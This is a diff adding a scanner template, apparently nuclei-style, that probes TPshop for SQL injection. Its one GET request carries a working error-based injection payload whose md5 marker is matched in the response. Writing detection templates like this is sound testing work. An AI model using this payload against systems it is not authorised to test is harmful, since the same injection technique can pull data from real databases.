@@ -1,0 +1,21 @@
+id: tpshop-sqli
+info:
+    name: tpshop-sqli
+    author: xlens
+    severity: high
+    reference:
+        - https://xz.aliyun.com/t/6635
+    tags: xlens-seed,tpshop-sqli
+variables:
+    r: '{{rand_int(800000000,1000000000)}}'
+http:
+    - id: r0
+      method: GET
+      path:
+        - '{{BaseURL}}/mobile/index/index2/id/1) and (select 1 from (select count(*),concat(0x716b627671,(select md5({{r}})),0x716b627671,floor(rand(0)*2))x from information_schema.tables group by x)a)--'
+      redirects: true
+      matchers-condition: and
+      matchers:
+        - type: dsl
+          dsl:
+            - contains(body, to_string(md5(to_string(r))))
